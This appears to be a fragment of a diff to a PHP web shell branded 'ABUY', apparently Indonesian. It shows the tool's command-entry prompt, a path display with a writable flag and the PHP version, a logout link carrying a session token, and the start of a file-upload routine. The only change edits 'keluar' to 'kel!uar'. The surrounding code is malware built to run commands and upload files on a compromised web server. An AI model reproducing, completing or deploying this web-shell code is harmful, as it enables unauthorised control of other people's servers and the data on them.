@@ -293,7 +293,7 @@ foreach(array_filter(explode(DIRECTORY_SEPARATOR,$p)) as $g){$bs=rtrim($bs,DIREC
 <span class=mut>$</span><input name=b style=flex:1 autofocus autocomplete=off><button>GO</button></form>
 <?php endif;?>
 <div class=ft><span><?=h($p)?> · r<?=wr($p)?'+':'-'?> · PHP <?=h(PHP_VERSION)?></span>
-<span><b>ABUY</b> © 2026 · <a href="?out=1&s=<?=$S?>">keluar</a></span></div>
+<span><b>ABUY</b> © 2026 · <a href="?out=1&s=<?=$S?>">kel!uar</a></span></div>
 <script>
 const T='<?=$t?>',C=<?=min(by(ini_get('post_max_size')?:'2M'),by(ini_get('upload_max_filesize')?:'2M'))?>;
 async function up(e){const f=document.getElementById('u').files[0],s=document.getElementById('st');if(!f)return true;e.preventDefault();
